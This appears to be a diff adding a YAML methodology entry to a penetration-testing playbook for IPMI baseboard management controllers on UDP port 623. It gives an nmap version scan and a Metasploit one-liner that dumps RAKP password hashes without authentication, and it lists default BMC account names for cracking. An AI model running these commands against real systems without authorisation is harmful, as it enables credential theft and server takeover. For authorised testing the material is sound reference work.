@@ -1,0 +1,38 @@
+id: ipmi
+title: IPMI Baseboard Management Controller (Port 623 UDP)
+category: network
+description: Methodology for Intelligent Platform Management Interface (IPMI / iDRAC / iLO) on UDP port 623. Covers RAKP 2.0 flaw hash dumping and Hashcat mode 7300 cracking.
+triggers:
+  ports:
+    - 623
+tags:
+  - ipmi
+  - idrac
+  - ilo
+  - rakp
+  - passwords
+techniques:
+  - id: ipmi-version-scan
+    title: IPMI Version & BMC Detection
+    phase: reconnaissance
+    purpose: Query the BMC (Baseboard Management Controller) to determine IPMI version (1.5 / 2.0) and vendor (Dell iDRAC / HP iLO / Supermicro).
+    commands:
+      - cmd: nmap -sU --script ipmi-version -p 623 {{TARGET}}
+    expectedOutput:
+      - '| ipmi-version: IPMI-2.0, Dell iDRAC9, UserAuth: password, kgHash: default'
+    commonMistakes:
+      - IPMI runs on UDP; use `nmap -sU`.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/623-udp-ipmi
+  - id: ipmi-dump-hashes
+    title: Dump RAKP User Hashes (Metasploit)
+    phase: exploitation
+    purpose: Exploit the IPMI 2.0 RAKP protocol flaw to request password verification hashes for any username without authentication.
+    commands:
+      - cmd: msfconsole -q -x "use auxiliary/scanner/ipmi/ipmi_dumphashes; set RHOSTS {{TARGET}}; run; exit"
+    expectedOutput:
+      - '[+] {{TARGET}}:623 - Hash found: admin:4a8f9c...:83e01...'
+    commonMistakes:
+      - 'Test common default BMC accounts: `root`, `ADMIN`, `Administrator`, `calvin`.'
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/623-udp-ipmi
